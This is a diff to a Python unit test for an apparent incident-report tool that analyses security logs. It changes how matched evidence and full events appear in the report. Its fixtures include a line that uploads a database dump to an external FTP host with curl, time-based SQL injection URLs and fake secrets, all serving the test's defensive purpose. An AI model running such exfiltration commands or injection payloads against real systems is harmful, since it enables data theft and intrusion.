@@ -20,6 +20,9 @@ from voyager import analyzers  # noqa: E402
 
 SECRET = "S3cretValue1"
 KEYDATA = "MIIEowSECRETKEYDATA"
+# the rest of a long log line around what a rule matched: not evidence, only the event
+NOISE_A = "NOISEMARKA " + "queue=batch worker=alpha stage=prepare retries=0 " * 3
+NOISE_B = "queue=batch worker=alpha stage=finish retries=0 " * 3 + "NOISEMARKB"
 SLEEPS = [f"/p?id={i}%27%20AND%20SLEEP(5)--" for i in range(25)]
 
 
@@ -38,7 +41,7 @@ def build_chain(src):
     shell = [{"_time": iso(41, 30), "host": "web-01", "index": "os", "sourcetype": "shell",
               "_raw": f"config db_password={SECRET} loaded"},
              {"_time": iso(42, 0), "host": "db-01", "index": "os", "sourcetype": "shell",
-              "_raw": f"curl -T /tmp/a.sql ftp://{EXT}/"},
+              "_raw": f"{NOISE_A} curl -T /tmp/a.sql ftp://{EXT}/ {NOISE_B}"},
              {"_time": iso(42, 10), "host": "db-01", "index": "os", "sourcetype": "shell",
               "_raw": f"-----BEGIN RSA PRIVATE KEY----- {KEYDATA}"}]
     (d / "part-0001.jsonl").write_text("".join(json.dumps(r) + "\n" for r in shell), encoding="utf-8")
@@ -157,6 +160,23 @@ class IncidentReportTest(unittest.TestCase):
                 self.assertIn("web · access", scope)
                 self.assertIn("UNION SELECT", scope)          # the SQL injection rule's criterion
                 self.assertIn("inferred", scope)
+
+    def test_evidence_is_what_matched_not_the_whole_event(self):
+        # owner, 2026-12-10: the steps showed every related event in full, not the relevant part
+        for name, text in self.both():
+            with self.subTest(name):
+                steps = text[text.find("Steps"):text.find("Indicators")]
+                self.assertIn(f"curl -T /tmp/a.sql ftp://{EXT}/", steps)
+                self.assertNotIn("NOISEMARK", steps)
+                self.assertNotIn("Events (", steps)
+
+    def test_whole_events_in_a_folded_appendix(self):
+        tail = self.html[self.html.find("Scope and limits"):]
+        self.assertIn("Events behind each step", tail)
+        self.assertIn("NOISEMARKA", tail)
+        self.assertIn("NOISEMARKB", tail)
+        self.assertRegex(self.html_raw, r'<section class="events">')
+        self.assertIn(".events{display:none}", self.html_raw)          # a printed or shared PDF leaves them out
 
     def test_html_needs_no_script(self):
         self.assertNotIn("<script", self.html_raw.lower())
